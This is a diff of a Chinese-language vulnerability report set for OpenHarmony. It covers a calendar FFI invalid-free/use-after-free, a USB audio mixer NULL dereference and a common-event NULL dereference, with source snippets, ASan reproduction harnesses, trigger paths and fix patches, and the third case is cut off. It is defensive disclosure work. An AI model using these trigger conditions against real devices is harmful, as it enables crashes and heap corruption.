@@ -4979,104 +6717,207 @@ int32_t ret = UsbFnCfgMgrCheckRegist(intf, registInfo, isDevProp, isRegist, &fnC
 | 项目 | 值 |
 |---|---|
 | 组件 | applications/standard/calendardata |
-| 源码文件 | calendarmanager/cj/src/cj_calendar.cpp |
-| 关键行号 | `CArrEventfree` 262-302（`free(&arr.head[i])` 在 300）；`VectorToCArrEvents` 347-369（L354 malloc、L359 提前设 size） |
+| 源码文件 | calendarmanager/cj/src/cj_calendar.cpp:262-302（CArrEventfree，free(&arr.head[i]) 在 L300） |
+| 关键行号 | [262, 302] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-416（释放后使用）/ CWE-590（释放非堆起始地址） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H` = 5.1） |
-| 评级依据 | `free(&arr.head[i])` 按元素地址释放 + `size` 提前置 N；错误分支触发，影响限于应用进程 |
+| CWE 分类 | CWE-416, CWE-590 |
+
+> 源码片段（`calendarmanager/cj/src/cj_calendar.cpp:262-302（CArrEventfree，free(&arr.head[i]) 在 L300）` 关键行号 [262, 302]，摘自案例目录 `source_snippet.txt`）：
 
 ```c
-CArrEvents CJCalendar::VectorToCArrEvents(std::vector<Event> &events, int32_t* errcode)
-{
-    arr.head = static_cast<CEvent *>(malloc(sizeof(CEvent) * events.size()));   // 354 整块分配
-    ...
-    arr.size = static_cast<int64_t>(events.size());          // 359 先置满
-    for (size_t i = 0; i < events.size(); i++) {
-        memset_s(&arr.head[i], sizeof(arr.head[i]), 0, sizeof(arr.head[i]));
-        *errcode = EventToCArrEvent(arr.head[i], events[i]);
-        if (*errcode != CJ_OK) { return arr; }               // 失败时 size=N、后段未初始化
+            }
+        }
     }
-}
 
-void CJCalendar::CArrEventfree(CArrEvents arr)
-{
-    for (int64_t i = 0; i < arr.size; i++) {
-        ...
-        free(&arr.head[i]);                                  // 300 释放元素地址
+    void CJCalendar::CArrEventfree(CArrEvents arr)
+    {
+        if (arr.head == nullptr) {
+            return;
+        }
+        for (int64_t i = 0; i < arr.size; i++) {
+            if (arr.head[i].title != nullptr) {
+                free(arr.head[i].title);
+            }
+            if (arr.head[i].timeZone != nullptr) {
+                free(arr.head[i].timeZone);
+            }
+            if (arr.head[i].description != nullptr) {
+                free(arr.head[i].description);
+            }
+            if (arr.head[i].service.description != nullptr) {
+                free(arr.head[i].service.description);
+            }
+            if (arr.head[i].service.type != nullptr) {
+                free(arr.head[i].service.type);
+            }
+            if (arr.head[i].service.uri != nullptr) {
+                free(arr.head[i].service.uri);
+            }
+            if (arr.head[i].identifier != nullptr) {
+                free(arr.head[i].identifier);
+            }
+            if (arr.head[i].reminderTime.head != nullptr) {
+                free(arr.head[i].reminderTime.head);
+            }
+            if (arr.head[i].attendee.head != nullptr) {
+                CArrAttendeeFree(arr.head[i].attendee);
+                free(arr.head[i].attendee.head);
+            }
+            if (arr.head[i].location.location != nullptr) {
+                free(arr.head[i].location.location);
+            }
+            CRecurrenceRuleFree(arr.head[i].recurrenceRule);
+            free(&arr.head[i]);
+        }
     }
-}
+
+    int32_t CJCalendar::EventToCArrEvent(CEvent& cevent, Event& event)
+    {
+        int32_t errcode = CJ_OK;
+
 ```
 
 ### 2. 漏洞详细描述
 
-`&arr.head[i]` 等于 `arr.head + i * sizeof(CEvent)`，只有 i==0 时才等于 `malloc` 返回的指针。
+VectorToCArrEvents 一次性 malloc(sizeof(CEvent)*n) 且先把 size 设为 n 再逐元素初始化；失败返回时 arr.size=n 而仅前 i 个元素被初始化。GetEvents 错误分支调用 CArrEventfree：循环末尾 free(&arr.head[i]) 释放的是数组元素地址——i=0 时等于 free(arr.head) 把整块释放，i>=1 读已释放元素并再次 free 其字段（含未初始化指针）。
 
-| i | `&arr.head[i]` | 后果 |
-|---|---|---|
-| 0 | == `arr.head` | 合法地址，但把**整块**释放了 |
-| 1 | `arr.head + sizeof(CEvent)` | 读已释放元素（UAF），对字段再 `free` |
+**触发条件**：FfiOHOSCalendarGetEvents → GetEvents；VectorToCArrEvents 中 EventToCArrEvent 失败（attendee / reminderTime / recurrenceRule 的成块 malloc 失败）且 events.size() >= 2，*errcode != 0 后调用 CArrEventfree，首轮即释放整块、第二轮起 UAF。
 
-叠加第二层：`size` 在初始化循环**之前**就置成 N；`EventToCArrEvent` 失败返回时后段元素（i+1..N-1）根本没被 `memset_s` 过，是原始堆内容（CWE-457）。清理循环对它们逐个判空并 `free`。
-
-**触发路径**（一个调用点）：
-`FfiOHOSCalendarGetEvents`（calendar_manager_ffi.cpp:110）→ `CJCalendar::GetEvents`（464）→ `*errcode != 0` → `CArrEventfree`（484）。`*errcode` 非零来自 `EventToCArrEvent` 的成块分配失败（attendee / reminderTime / recurrenceRule 数组）。
-
-**如实说明**：日常路径不可达，需要一次成块分配失败；`N >= 2` 才暴露（`N == 1` 时首轮 `free(arr.head)` 恰好合法）。一旦进入，失败处理本身就把「内存不足」升级成「堆破坏」。
+**影响路径**：FfiOHOSCalendarGetEvents（calendar_manager_ffi.cpp:110）→ CJCalendar::GetEvents（cj_calendar.cpp:464）→ CArrEventfree（L484）
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 ASan harness：CArrEventfree / CArrAttendeeFree / CRecurrenceRuleFree 逐字取自 cj_calendar.cpp L225-302 */
-CArrEvents arr;
-arr.head = malloc(sizeof(CEvent) * 2);      // 与 VectorToCArrEvents 的失败路径同形：size 已置满
-memset(arr.head, 0, sizeof(CEvent) * 2);
-arr.size = 2;
-cal.CArrEventfree(arr);                     // i=0 free(arr.head) 整块；i=1 读 arr.head[1].title
+/* Reproduction driver for calendar CJ FFI CArrEventfree (invalid free / UAF).
+ *
+ * Case: calendar_cj_eventfree_invalid_free
+ * Defect: applications/standard/calendardata/calendarmanager/cj/src/cj_calendar.cpp
+ *   L354: arr.head = malloc(sizeof(CEvent) * events.size());   // one block
+ *   L359: arr.size = events.size();                            // set before init loop
+ *   L300: for (i = 0; i < arr.size; i++) { ... free(&arr.head[i]); }  // per-element free
+ * On EventToCArrEvent() failure (size=N>=2), GetEvents (L484) calls CArrEventfree:
+ *   i=0 frees the whole block (== arr.head), i=1 reads freed arr.head[1].title.
+ *
+ * NOTE: this is a C++ source (the extracted functions are CJCalendar members);
+ *       build.sh compiles it with `c++ -x c++` (extension .c is the case-dir convention).
+ * Same as tools/harness/repro/calendar_cj/harness.cpp.
+ */
+/* Equivalent ASan harness for cj_calendar.cpp CArrEventfree (invalid free / UAF).
+ *
+ * Defect (CWE-415/416/590): VectorToCArrEvents() mallocs the whole array once
+ *   arr.head = malloc(sizeof(CEvent) * events.size());    (cj_calendar.cpp:354)
+ * and sets arr.size = events.size() BEFORE the per-element init loop (L359).
+ * On EventToCArrEvent() failure the array is returned with size = N and only
+ * the first i elements initialised; GetEvents (L484) then calls CArrEventfree:
+ *   for (i = 0; i < arr.size; i++) { ... free(&arr.head[i]); }   (L300)
+ * i==0 frees the whole block (== arr.head); i>=1 then reads/frees freed memory.
+ *
+ * What is verbatim: the 3 free/cleanup functions (extracted.inc).
+ * What is constructed: the CArrEvents state exactly as the failure path leaves
+ * it for the simplest case (all elements zeroed, size=N).
+ *
+ *   ./build.sh            trigger: size=2 -> i=0 frees the block, i=1 reads freed
+ *   ./build.sh control    size=1 -> i=0 free(arr.head), loop ends, exit 0
+ */
+#include "shim.h"
+
+namespace OHOS {
+namespace CalendarApi {
+#include "extracted.inc"
+}
+}
+
+#include <cstdio>
+
+int main(int argc, char** argv)
+{
+    const bool control = (argc > 1 && std::strcmp(argv[1], "control") == 0);
+    const int64_t n = control ? 1 : 2;
+
+    CArrEvents arr;
+    arr.head = static_cast<CEvent*>(std::malloc(sizeof(CEvent) * static_cast<size_t>(n)));
+    std::memset(arr.head, 0, sizeof(CEvent) * static_cast<size_t>(n));
+    arr.size = n;
+
+    std::fprintf(stderr, "[run] CArrEventfree(size=%lld, arr.head=%p)\n",
+                 (long long)n, (void*)arr.head);
+    std::fflush(stderr);
+
+    OHOS::CalendarApi::CJCalendar cal;
+    cal.CArrEventfree(arr);
+    std::fprintf(stderr, "[run] returned\n");
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/calendar_cj_eventfree_invalid_free/poc.c`（C++ 源，`c++ -x c++` 编译），脚本 `tools/harness/repro/calendar_cj/build.sh`。
-
-**运行结果（2026-12-15，等价 ASan）**：
-
-```
-trigger: [run] CArrEventfree(size=2, arr.head=0x516000000080)
-         ERROR: AddressSanitizer: heap-use-after-free on address 0x5160000001d0
-         READ of size 8；偏移 336 = CEvent[1].title（元素 304 + title 偏移 32）
-         freed by ... CArrEventfree（i=0 的 free(&arr.head[0])）          -> trigger_exit=1
-control: size=1 -> free(arr.head) 合法，返回                                -> control_exit=0
-```
-
-**层级为「等价 ASan」**：三个清理函数逐字取自 OH；输入按失败路径返回时的状态构造（size=N、元素清零），未驱动 `VectorToCArrEvents` 全流程（依赖日历 Event 类）。
+**PoC 使用方法**：
+['bash tools/harness/repro/calendar_cj/build.sh          # trigger -> ASan heap-use-after-free', 'bash tools/harness/repro/calendar_cj/build.sh control  # size=1 -> exit 0']
 
 ### 4. 影响分析
 
-- **影响模块**：`applications/standard/calendardata` 的 CJ FFI 桥接层（`calendarmanager/cj`）。
-- **影响功能**：`FfiOHOSCalendarGetEvents` 的错误清理路径；正常路径下 `CArrEvents` 也无人释放（FFI 无对应 free 导出）→ 泄漏。
-- **影响版本**：v6.0、v7.0、master 在位；v4.1 / v5.0 / v5.1 无 `cj` 目录（CJ 桥接层 6.0 引入）→ 未受影响。
-- **严重程度**：Medium（5.1）。堆元数据破坏 / 崩溃，限于调用应用进程，不构成提权。
+**影响的代码模块**：applications/standard/calendardata
+
+**影响的功能模块**：applications/standard/calendardata · calendarmanager/cj/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 daf262817ba8 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 3 = 运行实证 1 + 符号探测 2；not_affected 3；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-```c
-/* CArrEventfree：删掉循环内的 free(&arr.head[i])，改为循环外释放整块 */
-        CRecurrenceRuleFree(arr.head[i].recurrenceRule);
-    }
-    free(arr.head);
-}
+CArrEventfree 改为循环内只释放元素字段、循环外 free(arr.head)（现 L300 的 free(&arr.head[i]) 删除）；VectorToCArrEvents 的 arr.size 在失败返回前置为已初始化元素数 i。见 cases/calendar_cj_eventfree_invalid_free/patch.diff（镜像 patches/calendar_cj_eventfree_invalid_free.patch）。
 
-/* VectorToCArrEvents：size 只在成功后落定；失败时收敛为已初始化元素数 */
-        for (size_t i = 0; i < events.size(); i++) {
-            ...
-            if (*errcode != CJ_OK) {
-                arr.size = static_cast<int64_t>(i);
-                return arr;
-            }
-        }
-        arr.size = static_cast<int64_t>(events.size());
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/applications/standard/calendardata/calendarmanager/cj/src/cj_calendar.cpp
++++ b/applications/standard/calendardata/calendarmanager/cj/src/cj_calendar.cpp
+@@ -297,8 +297,8 @@
+                 free(arr.head[i].location.location);
+             }
+             CRecurrenceRuleFree(arr.head[i].recurrenceRule);
+-            free(&arr.head[i]);
+         }
++        free(arr.head);
+     }
+ 
+     int32_t CJCalendar::EventToCArrEvent(CEvent& cevent, Event& event)
+@@ -356,15 +356,16 @@
+             *errcode = CJ_ERR_OUT_OF_MEMORY;
+             return arr;
+         }
+-        arr.size = static_cast<int64_t>(events.size());
+         for (size_t i = 0; i < events.size(); i++) {
+             memset_s(&arr.head[i], sizeof(arr.head[i]), 0, sizeof(arr.head[i]));
+             *errcode = EventToCArrEvent(arr.head[i], events[i]);
+             if (*errcode != CJ_OK) {
+                 LOG_ERROR("Event To CArrEvent failed.");
++                arr.size = static_cast<int64_t>(i);
+                 return arr;
+             }
+         }
++        arr.size = static_cast<int64_t>(events.size());
+         return arr;
+     }
+ 
+
 ```
-
-补丁见 `cases/calendar_cj_eventfree_invalid_free/patch.diff`（镜像 `patches/calendar_cj_eventfree_invalid_free.patch`）。
 
 ---
 
@@ -5086,95 +6927,199 @@ control: size=1 -> free(arr.head) 合法，返回                               
 
 | 项目 | 值 |
 |---|---|
-| 组件 | drivers/hdf_core（HDF 音频 USB 驱动） |
-| 源码文件 | framework/model/audio/usb/src/audio_usb_mixer.c |
-| 关键行号 | `UsbBuildMixerUnitCtlInitKcontrol` 1647-1659；`AudioUsbBuildMixerUnitCtl` 1661-1714（L1698 调用 / L1699 解引用） |
+| 组件 | drivers/hdf_core |
+| 源码文件 | drivers/hdf_core/framework/model/audio/usb/src/audio_usb_mixer.c:1647-1659（UsbBuildMixerUnitCtlInitKcontrol） |
+| 关键行号 | [1647, 1699] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | 必然空指针读；触发为 USB 音频设备描述符中的 MIXER UNIT，驱动域崩溃 |
+| CWE 分类 | CWE-476 |
+
+> 源码片段（`drivers/hdf_core/framework/model/audio/usb/src/audio_usb_mixer.c:1647-1659（UsbBuildMixerUnitCtlInitKcontrol）` 关键行号 [1647, 1699]，摘自案例目录 `source_snippet.txt`）：
 
 ```c
+    hdrTem = (uintptr_t)(hdr + hdr[0]);
+    return ctlTem > hdrTem;
+}
+
 static void UsbBuildMixerUnitCtlInitKcontrol(struct AudioKcontrol *kcontrol, struct UsbMixerElemInfo *mixElemInfo)
 {
-    kcontrol = &g_usbFeatureUnitCtl;                    // 1649 只改本地副本
+    kcontrol = &g_usbFeatureUnitCtl;
     kcontrol->name = (char *)OsalMemCalloc(KCTL_NAME_LEN);
-    ...
+    if (kcontrol->name == NULL) {
+        AUDIO_DEVICE_LOG_ERR("OsalMemCalloc name is failed");
+        OsalMemFree(mixElemInfo->privateData);
+        OsalMemFree(mixElemInfo);
+        return;
+    }
+    kcontrol->privateValue = (unsigned long)(uintptr_t)(void *)mixElemInfo;
     DListHeadInit(&kcontrol->list);
 }
 
-static void AudioUsbBuildMixerUnitCtl(...)
+static void AudioUsbBuildMixerUnitCtl(struct UsbMixerBuild *state, struct uac_mixer_unit_descriptor *desc,
+    struct MixerUnitCtlParam *mixCtlParam, int32_t unitId, struct UsbAudioTerm *usbAudioTerm)
 {
-    struct AudioKcontrol *kcontrol = NULL;              // 1666
-    ...
-    UsbBuildMixerUnitCtlInitKcontrol(kcontrol, mixElemInfo);            // 1698 按值
-    len = AudioUsbCheckMappedName(map, kcontrol->name, KCTL_NAME_LEN);  // 1699 解引用 NULL
+
 ```
 
 ### 2. 漏洞详细描述
 
-`kcontrol` 是 `struct AudioKcontrol *` 初值 NULL；按值传给 helper 后被调方把**形参**重指向全局对象，调用方仍拿到 NULL，紧接着 `kcontrol->name` 就是对 NULL 的解引用。
+UsbBuildMixerUnitCtlInitKcontrol 的形参是一级指针，函数体首句把形参重指向全局 g_usbFeatureUnitCtl 并初始化其 name/privateValue/list——调用方 kcontrol 仍是 NULL；下一行 AudioUsbCheckMappedName(map, kcontrol->name, ...) 解引用。同文件 AudioUsbFeatureCtlInit 用二级指针并让调用方复检（L1367/L1495），大小写对照可见是抄写时把 ** 降成 *。
 
-同文件对照：`AudioUsbFeatureCtlInit(..., struct AudioKcontrol **kcontrol, ...)`（L1367）用二级指针 `*kcontrol = &g_usbFeatureUnitCtl`，调用方（L1495）随即 `if (ret != HDF_SUCCESS || kcontrol == NULL)` 复检——两份实现面向同一个全局对象，mixer 版是把 `**` 降成 `*`、丢了 `&`。
+**触发条件**：插入带 MIXER UNIT 描述符的 USB 音频设备 → 枚举 → HDF 音频驱动建卡 → AudioUsbMixerControls → AudioUsbParseUnit → AudioUsbBuildMixerUnitCtl → UsbBuildMixerUnitCtlInitKcontrol(kcontrol=NULL, ...) → L1699 kcontrol->name 解引用。路径上无提前返回（map==NULL 直达，见 L1673 条件）。
 
-**可达性**（逐层）：
-
-| 层级 | 位置 | 说明 |
-|---|---|---|
-| 触发 | `audio_usb_codec_ops.c:34` | `AudioUsbCreateMixer()`，HDF 音频 codec 设备初始化 |
-| → | `audio_usb_mixer.c:2067` | `AudioUsbMixerControls()` 遍历接口描述符 |
-| → | `AudioUsbParseUnit` → `AudioUsbParseMixerUnit` | MIXER UNIT（0x0004/0x2004）分支 |
-| → | `AudioUsbBuildMixerUnitCtl` | L1698 → L1699 崩溃 |
-
-L1673 的 `map` 守卫不拦：`state->map` 被 memset 清零 → `AudioUsbFindMap(NULL,…)` 返回 NULL → 条件为假，继续往下走。描述符来自外部 USB 设备。
+**影响路径**：AudioUsbCreateMixer（audio_usb_codec_ops.c:34）→ AudioUsbMixerControls → AudioUsbParseUnit → AudioUsbBuildMixerUnitCtl
 
 ### 3. PoC 源代码
 
 ```c
-/* 等价 ASan harness：两个函数逐字取自 audio_usb_mixer.c L1647-1714 */
-struct AudioKcontrol *kcontrol = NULL;          /* 与被调函数入口同形 */
-...
-AudioUsbBuildMixerUnitCtl(&state, desc, &param, 1, NULL);
-   // → UsbBuildMixerUnitCtlInitKcontrol(NULL, info) 返回后 kcontrol 仍是 NULL
-   // → len = AudioUsbCheckMappedName(map, kcontrol->name, ...)  → SEGV
+/* Reproduction driver for audio_usb_mixer AudioUsbBuildMixerUnitCtl null deref.
+ *
+ * Case: audio_usb_mixer_buildunitctl_null_deref
+ * Defect: drivers/hdf_core/framework/model/audio/usb/src/audio_usb_mixer.c
+ *   L1647 UsbBuildMixerUnitCtlInitKcontrol(struct AudioKcontrol *kcontrol, ...)
+ *   L1649     kcontrol = &g_usbFeatureUnitCtl;      // only the local copy
+ *   L1698 UsbBuildMixerUnitCtlInitKcontrol(kcontrol, mixElemInfo);  // kcontrol still NULL
+ *   L1699 len = AudioUsbCheckMappedName(map, kcontrol->name, ...);  // NULL deref
+ *
+ * Same as tools/harness/repro/audio_usb_mixer/harness.c (extracted.inc = L1647-1659
+ * and L1661-1714 copied verbatim; see build.sh, compiled with -O0 on purpose).
+ */
+/* Equivalent ASan harness for audio_usb_mixer.c AudioUsbBuildMixerUnitCtl.
+ *
+ * Defect (CWE-476): UsbBuildMixerUnitCtlInitKcontrol takes struct AudioKcontrol *
+ * by value and does  kcontrol = &g_usbFeatureUnitCtl;  — the caller's
+ * AudioKcontrol *kcontrol (initialised to NULL) is never updated. Back in
+ * AudioUsbBuildMixerUnitCtl the very next statement dereferences it:
+ *     len = AudioUsbCheckMappedName(map, kcontrol->name, KCTL_NAME_LEN);
+ * (L1699 in audio_usb_mixer.c). Sibling function AudioUsbFeatureCtlInit does it
+ * correctly with a double pointer (L1367) and the caller re-checks
+ * kcontrol == NULL (L1495).
+ *
+ *   ./build.sh            trigger -> SEGV at kcontrol->name (NULL), extracted.inc:54
+ *   ./build.sh control    call the init helper directly and print the caller's pointer
+ */
+#include "shim.h"
+
+static struct AudioKcontrol g_usbFeatureUnitCtl;   /* same file:1286 (static) */
+
+#include "extracted.inc"
+
+int main(int argc, char **argv)
+{
+    const bool control = (argc > 1 && strcmp(argv[1], "control") == 0);
+
+    if (control) {
+        /* control: show the by-value helper cannot update the caller's pointer */
+        struct UsbMixerElemInfo info;
+        memset(&info, 0, sizeof(info));
+        struct AudioKcontrol *k = NULL;
+        fprintf(stderr, "[run] control: k before = %p\n", (void *)k);
+        UsbBuildMixerUnitCtlInitKcontrol(k, &info);
+        fprintf(stderr, "[run] control: k after helper = %p (still NULL)\n", (void *)k);
+        fprintf(stderr, "[run] control: done\n");
+        return 0;
+    }
+
+    struct UsbMixerBuild state;
+    memset(&state, 0, sizeof(state));
+    struct UsbMixerInterface mixer;
+    memset(&mixer, 0, sizeof(mixer));
+    state.mixer = &mixer;
+    struct AudioCard card;
+    memset(&card, 0, sizeof(card));
+    static struct AudioUsbDriver driver;
+    memset(&driver, 0, sizeof(driver));
+    driver.audioCard = &card;
+    state.audioUsbDriver = &driver;
+
+    struct MixerUnitCtlParam param;
+    param.numOuts = 1;
+    param.itemChannels = 2;
+
+    struct uac_mixer_unit_descriptor *desc = NULL;
+
+    fprintf(stderr, "[run] AudioUsbBuildMixerUnitCtl numOuts=%d itemChannels=%d\n",
+            param.numOuts, param.itemChannels);
+    fflush(stderr);
+    AudioUsbBuildMixerUnitCtl(&state, desc, &param, /*unitId*/ 1, /*usbAudioTerm*/ NULL);
+    fprintf(stderr, "[run] returned\n");
+    return 0;
+}
+
 ```
 
-完整驱动见 `cases/audio_usb_mixer_buildunitctl_null_deref/poc.c`，脚本 `tools/harness/repro/audio_usb_mixer/build.sh`（-O0 编译：-O1 下桩被内联会把 `kcontrol->name` 的加载优化掉）。
-
-**运行结果（2026-12-15，等价 ASan）**：
-
-```
-trigger: [run] AudioUsbBuildMixerUnitCtl numOuts=1 itemChannels=2
-         ERROR: AddressSanitizer: SEGV on unknown address 0x000000000000
-         READ memory access；栈顶 AudioUsbBuildMixerUnitCtl extracted.inc:54
-         （= audio_usb_mixer.c:1699 的 kcontrol->name 行）  -> trigger_exit=1
-control: 直接调 helper：k before=(nil) -> k after=(nil) (still NULL)，exit 0
-```
-
-**层级为「等价 ASan」**：两个函数逐字取自 OH；结构体按源文件复制，OSAL / audio core 为桩；未在真机驱动域运行。
+**PoC 使用方法**：
+['bash tools/harness/repro/audio_usb_mixer/build.sh          # trigger -> ASan SEGV at kcontrol->name', 'bash tools/harness/repro/audio_usb_mixer/build.sh control  # helper leaves caller pointer NULL']
 
 ### 4. 影响分析
 
-- **影响模块**：`drivers/hdf_core` 的音频 USB 驱动（HDF usb audio）。
-- **影响功能**：带 MIXER UNIT 描述符的 USB 音频设备建卡流程；`AudioUsbBuildMixerUnitCtl` 必然空指针读 → 驱动域崩溃。
-- **影响版本**：v5.0 / v5.1 / v6.0 / v7.0 / master 在位；v4.1 为内联写法未受影响。
-- **严重程度**：Medium（5.5）。属拒绝服务 / 稳定性缺陷，不是越权或内存破坏。
+**影响的代码模块**：drivers/hdf_core
+
+**影响的功能模块**：drivers/hdf_core · framework/model/audio/usb/src
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: — not_affected（符号探测：该分支源码无该文件或漏洞符号）
+- v5.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v5.1: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v6.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- v7.0: 🔴 affected（符号探测：该分支源码中漏洞函数/形态在位，行号级记录）
+- master: 🔴 affected（运行实证：验证基线 c5b2c04a7303 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 5 = 运行实证 1 + 符号探测 4；not_affected 1；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: ？ 无上游版本信息，无法预测
+- [预测] v5.0: ？ 无上游版本信息，无法预测
+- [预测] v5.1: ？ 无上游版本信息，无法预测
+- [预测] v6.0: ？ 无上游版本信息，无法预测
+- [预测] v7.0: ？ 无上游版本信息，无法预测
+- [预测] master: ？ 无上游版本信息，无法预测
 
 ### 5. 修复建议
 
-```c
-static void UsbBuildMixerUnitCtlInitKcontrol(struct AudioKcontrol **kcontrol,
-                                             struct UsbMixerElemInfo *mixElemInfo)
-{
-    *kcontrol = &g_usbFeatureUnitCtl;
-    (*kcontrol)->name = (char *)OsalMemCalloc(KCTL_NAME_LEN);
-    ...
-}
-/* 调用处 */
-UsbBuildMixerUnitCtlInitKcontrol(&kcontrol, mixElemInfo);
-```
+UsbBuildMixerUnitCtlInitKcontrol 的形参改为二级指针 struct AudioKcontrol **kcontrol，调用处传 &kcontrol（同文件 AudioUsbFeatureCtlInit 的写法），并在调用后复检 kcontrol == NULL。见 cases/audio_usb_mixer_buildunitctl_null_deref/patch.diff（镜像 patches/audio_usb_mixer_buildunitctl_null_deref.patch）。
 
-补丁见 `cases/audio_usb_mixer_buildunitctl_null_deref/patch.diff`（镜像 `patches/audio_usb_mixer_buildunitctl_null_deref.patch`）。
+**修复补丁**（`patch.diff`）：
+```diff
+--- a/drivers/hdf_core/framework/model/audio/usb/src/audio_usb_mixer.c
++++ b/drivers/hdf_core/framework/model/audio/usb/src/audio_usb_mixer.c
+@@ -1644,18 +1644,18 @@
+     return ctlTem > hdrTem;
+ }
+ 
+-static void UsbBuildMixerUnitCtlInitKcontrol(struct AudioKcontrol *kcontrol, struct UsbMixerElemInfo *mixElemInfo)
++static void UsbBuildMixerUnitCtlInitKcontrol(struct AudioKcontrol **kcontrol, struct UsbMixerElemInfo *mixElemInfo)
+ {
+-    kcontrol = &g_usbFeatureUnitCtl;
+-    kcontrol->name = (char *)OsalMemCalloc(KCTL_NAME_LEN);
+-    if (kcontrol->name == NULL) {
++    *kcontrol = &g_usbFeatureUnitCtl;
++    (*kcontrol)->name = (char *)OsalMemCalloc(KCTL_NAME_LEN);
++    if ((*kcontrol)->name == NULL) {
+         AUDIO_DEVICE_LOG_ERR("OsalMemCalloc name is failed");
+         OsalMemFree(mixElemInfo->privateData);
+         OsalMemFree(mixElemInfo);
+         return;
+     }
+-    kcontrol->privateValue = (unsigned long)(uintptr_t)(void *)mixElemInfo;
+-    DListHeadInit(&kcontrol->list);
++    (*kcontrol)->privateValue = (unsigned long)(uintptr_t)(void *)mixElemInfo;
++    DListHeadInit(&(*kcontrol)->list);
+ }
+ 
+ static void AudioUsbBuildMixerUnitCtl(struct UsbMixerBuild *state, struct uac_mixer_unit_descriptor *desc,
+@@ -1695,7 +1695,7 @@
+     /* get min/max values */
+     AudioUsbCtlGetMinMaxVal(mixElemInfo, 0, NULL);
+ 
+-    UsbBuildMixerUnitCtlInitKcontrol(kcontrol, mixElemInfo);
++    UsbBuildMixerUnitCtlInitKcontrol(&kcontrol, mixElemInfo);
+     len = AudioUsbCheckMappedName(map, kcontrol->name, KCTL_NAME_LEN);
+     if (len == 0 && AudioUsbGetTermName(state->audioUsbDriver, usbAudioTerm, kcontrol->name, KCTL_NAME_LEN, 0) == 0) {
+         (void)sprintf_s(kcontrol->name, KCTL_NAME_LEN, "Mixer Source %d", mixCtlParam->itemChannels + 1);
+
+```
 
 ---
 
@@ -5185,91 +7130,170 @@ UsbBuildMixerUnitCtlInitKcontrol(&kcontrol, mixElemInfo);
 | 项目 | 值 |
 |---|---|
 | 组件 | base/notification/common_event_service |
-| 源码文件 | interfaces/kits/cj/src/parameter_parse.cpp |
-| 关键行号 | `SetDataParameters` 第 160-165 行（循环 162、`head->key` 解引用 164） |
+| 源码文件 | base/notification/common_event_service/interfaces/kits/cj/src/parameter_parse.cpp:160-165（SetDataParameters） |
+| 关键行号 | [160, 165] |
 | CVE 编号 | （新发现） |
-| CWE 分类 | CWE-476（空指针解引用） |
-| 严重程度 | Medium（CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5） |
-| 评级依据 | 本地 CJ FFI 入口，调用方可控 CArrParameters{head=NULL,size>0} 进入循环后对 head->key 解引用；影响限于调用进程 |
+| CWE 分类 | CWE-476 |
 
-```cpp
-void SetDataParameters(CArrParameters parameters, WantParams &wantP)   // parameter_parse.cpp:160
-{
-    for (int i = 0; i < parameters.size; i++) {
-        auto head = parameters.head + i;          // head 本身从未判空
-        auto key = std::string(head->key);        // 164：head->key 解引用（且 key 也不判空）
-        ...
+> 源码片段（`base/notification/common_event_service/interfaces/kits/cj/src/parameter_parse.cpp:160-165（SetDataParameters）` 关键行号 [160, 165]，摘自案例目录 `source_snippet.txt`）：
+
+```c
+        }
+        return;
+    }
+
+    void SetDataParameters(CArrParameters parameters, WantParams &wantP)
+    {
+        for (int i = 0; i < parameters.size; i++) {
+            auto head = parameters.head + i;
+            auto key = std::string(head->key);
+            if (head->valueType == I32_TYPE) { // int32_t
+                wantP.SetParam(key, OHOS::AAFwk::Integer::Box(*static_cast<int32_t *>(head->value)));
+            } else if (head->valueType == DOUBLE_TYPE) { // double
+                wantP.SetParam(key, OHOS::AAFwk::Double::Box(*static_cast<double *>(head->value)));
+            } else if (head->valueType == STR_TYPE) { // std::string
+
 ```
 
 ### 2. 漏洞详细描述
 
-循环边界只取 `parameters.size`，`parameters.head` 未做判空。`CArrParameters` 是 CJ 结构体 `{CParameters *head; int64_t size;}`（`common_event_defination.h`），由调用方填充。传 `{head=NULL, size>0}` 时 `head = parameters.head + i` 为小地址，第 164 行 `head->key`（偏移 8）解引用即 SIGSEGV。
+SetDataParameters 以 parameters.size 为循环边界，循环体内 `auto head = parameters.head + i; auto key = std::string(head->key);`——parameters.head 本身未判空。传 {head=NULL,size>0} 时 head+i 为小地址，head->key（偏移 8）在第 164 行解引用即崩。另：head->key 也不判空（os_account 同族在第 163 行有 key 判空，这里是直接 std::string(head->key)）。
 
